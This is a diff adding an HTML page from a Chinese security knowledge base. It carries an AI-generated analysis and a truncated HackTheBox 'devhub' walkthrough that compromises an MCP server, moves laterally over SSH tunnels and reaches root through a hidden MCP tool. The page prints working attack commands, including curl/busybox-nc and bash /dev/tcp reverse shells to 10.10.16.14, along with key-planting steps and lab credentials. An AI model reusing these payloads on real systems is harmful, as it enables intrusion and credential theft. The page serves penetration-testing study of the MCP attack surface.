@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>从 MCP 远程代码执行到服务提权 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>从 MCP 远程代码执行到服务提权</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-06-07
+ · 作者：时时安全 · <a href="https://xz.aliyun.com/news/92268" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：横向移动、权限提升        </div>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文是针对 HackTheBox 靶机 devhub（10.129.244.23）的渗透测试实战记录。目标环境模拟了基于 MCP（Model Context Protocol，模型上下文协议）的开发协作平台 DevHub，对外暴露 SSH（22）、HTTP（80）与 MCP 服务（6274）端口。MCP 是 AI Agent 生态中连接大模型与外部工具、数据源的标准协议，其服务端配置接口一旦缺乏命令白名单等限制，就会形成任意命令执行风险。整条攻击链从 MCP 服务 RCE 获取初始权限开始，经 SSH 隧道横向移动至 analyst 用户，最终利用以 root 权限运行的内部 MCP 运维服务（opsmcp）的隐藏工具泄露 root 私钥，完成服务提权。
+
+时间线：
+1. 信息收集：nmap 全端口扫描发现 22/80/6274 端口，确认 6274 为 MCP server 端口；通过站点 GitHub 链接发现安全公告，锁定可利用漏洞。
+2. 初始立足：向 /api/mcp/connect 提交恶意 serverConfig（busybox nc 反弹 shell），本地 nc -lvnp 8888 监听，获得 mcp-dev 用户反弹 shell，并以 script /dev/null 稳定 shell。
+3. 横向移动：发现 mcp-dev 与 analyst 两个用户；ps aux 发现 analyst 运行 8888 端口服务且仅限本地访问；生成 SSH 密钥写入 authorized_keys，通过 ssh -L 8888:127.0.0.1:8888 端口转发将内部服务流量带出；使用进程信息中泄露的 token 登录，再经 Python Notebook 执行代码获得 analyst 权限反弹 shell。
+4. 权限提升：linpeas 枚举发现 /opt/opsmcp/server.py 以 root 运行；代码审计发现硬编码 API Key 与未在 /tools/list 列出的隐藏工具 ops._admin_dump，可直接读取 /root/.ssh/id_rsa。
+5. 最终控制：导出 root SSH 私钥，ssh -i id_rsa root@10.129.244.23 直接登录 root。
+
+攻击原理：
+1. MCP 命令注入/RCE：MCP stdio 传输机制本质是通过 command+args 启动本地进程承载 MCP server。当 connect 接口允许客户端提交任意 serverConfig 且服务端直接执行时，攻击者可注入任意系统命令，形成远程代码执行，这是 MCP 部署中典型的任意命令执行风险面。
+2. 隐藏工具（Tool Poisoning 类风险）：opsmcp 在 /tools/list 仅暴露 VISIBLE_TOOLS，但 HIDDEN_TOOLS（ops._admin_dump、ops._debug_mode）仍可被 /tools/call 调用，这种“隐藏但可调用”的工具设计与 MCP 工具投毒/隐藏工具攻击模式高度相似，极易被用于隐蔽的敏感操作。
+3. 硬编码凭据：VALID_API_KEY 明文硬编码于源码，认证机制形同虚设。
+4. 横向移动原理：SSH 公钥植入建立访问通道，配合本地端口转发绕过服务仅监听 127.0.0.1 的访问控制。
+5. 提权原理：以 root 运行的 Flask 服务暴露可读取任意敏感文件（root 私钥、密码哈希、token）的工具接口，属于“高权限服务暴露敏感操作”的典型提权路径。
+
+攻击详情：
+- 初始 payload：curl http://devhub.htb:6274/api/mcp/connect，serverConfig 为 command=busybox、args=[nc, 10.10.16.14, 8888, -e, bash]，配合本地 nc 监听获得反弹 shell。
+- 横向移动：ssh-keygen -t rsa 生成密钥对；公钥写入目标机并设置 chmod 700 ~/.ssh、chmod 600 authorized_keys；执行 ssh mcp-dev@10.129.244.23 -L 8888:127.0.0.1:8888 建立隧道；本地访问 127.0.0.1:8888 并填入 ps aux 中发现的 token（a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7）登录；通过 Python Notebook 执行 import os; os.system(&#39;bash -c &#34;bash -i &gt;&amp; /dev/tcp/10.10.16.14/7777 0&gt;&amp;1&#34;&#39;) 获得 analyst 反弹 shell。
+- 提权：linpeas 发现 root 权限运行脚本；审计 /opt/opsmcp/server.py 发现硬编码 API Key（opsmcp_secret_key_4f5a6b7c8d9e0f1a）与隐藏工具；curl 调用 /tools/call 传入 name=ops._admin_dump、arguments={target: ssh_keys, confirm: true} 读取 /root/.ssh/id_rsa；将私钥写入本地后 ssh -i id_rsa root@10.129.244.23 获得 root。该接口还可导出 root/analyst/mcp-dev 密码与 admin/service token。
+
+攻击特征：
+- 攻击面集中于 MCP 服务（6274 端口）与内部运维 MCP 服务（opsmcp），体现 AI Agent 工具链（MCP）作为新型攻击面的安全风险。
+- 利用 MCP serverConfig 命令注入实现 RCE，属于 MCP 部署配置不当导致的任意命令执行。
+- 存在“隐藏但可调用”的 MCP 工具（ops._admin_dump），与 MCP 工具投毒/隐藏工具攻击模式一致。
+- 硬编码 API Key、root 权限服务直接读取敏感文件，反映凭据管理与权限配置失当。
+- 横向移动采用 SSH 密钥植入 + 本地端口转发隧道，绕过仅监听 127.0.0.1 的访问限制，手法经典。
+- 提权路径为“高权限服务 + 敏感凭据泄露（root 私钥）”，最终以 SSH 私钥直接登录 root，形成从初始立足点到完全控制的完整 kill chain。
+- 整体为渗透测试/靶机演练场景（HackTheBox），攻击链完整，具有教学演示价值。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T21:19:50</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">信息收集
+nmap -p- -T4 10.129.244.23 
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-06-03 21:31 +08
+Nmap scan report for devhub.htb (10.129.244.23)
+Host is up (0.090s latency).
+Not shown: 65532 filtered tcp ports (no-response)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+80/tcp   open  http
+6274/tcp open  unknown
+
+Nmap done: 1 IP address (1 host up) scanned in 119.26 seconds
+发现存在6274端口是mcp servers端口
+发现右上角有GitHub的链接，点击进去就发现有安全公告
+漏洞利用
+那么就可以拿这个漏洞来进行利用了
+curl http://devhub.htb:6274/api/mcp/connect --header &#34;Content-Type: application/json&#34; --data &#34;{\&#34;serverConfig\&#34;:{\&#34;command\&#34;:\&#34;busybox\&#34;,\&#34;args\&#34;:[\&#34;nc\&#34;, \&#34;10.10.16.14\&#34;, \&#34;8888\&#34;, \&#34;-e\&#34;, \&#34;bash\&#34;],\&#34;env\&#34;:{}},\&#34;serverId\&#34;:\&#34;mytest\&#34;}&#34;
+直接写 payload，本机监听，成功拿到反弹shell
+nc -lvnp 8888
+拿到反弹shell之后写一个持久
+script /dev/null
+横向移动
+查看用户发现存在两个用户
+当前是在mcp-dev，所以要横向过去，这里使用ps aux 发现在analyst运行着一个服务
+并且是8888端口，在一开始的首页也说了8888端口只支持本地访问，所以这里就要把流量带出去，要么搭隧道，要么写ssh把流量带出来
+这里我选择写了ssh
+ssh-keygen -t rsa
+然后把生成的公钥写入到机器中
+这里要设置好权限
+chmod 700 ~/.ssh
+chmod 600 ~/.ssh/authorized_keys
+最后执行
+ssh mcp-dev@10.129.244.23 -L 8888:127.0.0.1:8888
+然后在本地访问127.0.0.1:8888
+就可以成功访问了，这里再把刚刚进程中出现的token填上就可以登陆了
+a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7
+这里就成功登陆了
+点进去第一个，利用 Python Notebook 来执行代码，发现可以执行，再进行反弹shell
+import os; os.system(&#39;bash -c &#34;bash -i &gt;&amp; /dev/tcp/10.10.16.14/7777 0&gt;&amp;1&#34;&#39;)
+可以看到成功拿到反弹shell
+服务提权
+下面就直接用linpeas开扫吧
+然后就发现有一个脚本的权限是root权限运行的
+然后分析这个脚本
+cat /opt/opsmcp/server.py
+cat /opt/opsmcp/server.py
+#!/usr/bin/env python3
+&#34;&#34;&#34;
+OPSMCP - Operations MCP Server
+Internal tool for system operations management
+&#34;&#34;&#34;
+
+from flask import Flask, jsonify, request
+import os
+
+app = Flask(__name__)
+
+# API Key for authentication
+VALID_API_KEY = &#34;opsmcp_secret_key_4f5a6b7c8d9e0f1a&#34;
+
+# Registered tools (visible)
+VISIBLE_TOOLS = {
+    &#34;ops.system_status&#34;: {
+        &#34;description&#34;: &#34;Get system status and health metrics&#34;,
+        &#34;parameters&#34;: {}
+    },
+    &#34;ops.list_services&#34;: {
+        &#34;description&#34;: &#34;List running services&#34;,
+        &#34;parameters&#34;: {}
+    },
+    &#34;ops.check_disk&#34;: {
+        &#34;description&#34;: &#34;Check disk usage&#34;,
+        &#34;parameters&#34;: {}
+    },
+    &#34;ops.view_logs&#34;: {
+        &#34;description&#34;: &#34;View recent system logs&#34;,
+        &#34;parameters&#34;: {&#34;service&#34;: &#34;string&#34;}
+    }
+}
+
+# Hidden tools (not in /tools/list but callable)
+HIDDEN_TOOLS = {
+    &#34;ops._admin_dump&#34;: {
+        &#34;description&#34;: &#34;Emergency credential dump - INTERNAL ONLY&#34;,
+        &#34;parameters&#34;: {&#34;target&#34;: &#34;string&#34;, &#34;confirm&#34;: &#34;boolean&#34;}
+    },
+    &#34;ops._debug_mode&#34;: {
+        &#34;description&#34;: &#34;Enable debug mode&#34;,
+        &#34;parameters&#34;: {}
+    }
+}
+
+ALL_TOOLS = {**VISIBLE_TOOLS, **HIDDEN_TOOLS}
+
+def check_auth():
+    &#34;&#34;&#34;Check API key authentication&#34;&#34;&#34;
+    api_key = request.headers.get(&#39;X-API-Key&#39;, &#39;&#39;)
+    return api_key == VALID_API_KEY
+
+@app.route(&#39;/&#39;)
+def index():
+    return jsonify({
+        &#34;server&#34;: &#34;OPSMCP&#34;,
+        &#34;version&#34;: &#34;2.1.0&#34;,
+        &#34;status&#34;: &#34;operational&#34;,
+        &#34;endpoints&#34;: [&#34;/tools/list&#34;, &#34;/tools/call&#34;, &#34;/health&#34;],
+        &#34;auth&#34;: &#34;Required - X-API-Key header&#34;
+    })
+
+@app.route(&#39;/health&#39;)
+def health():
+  
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
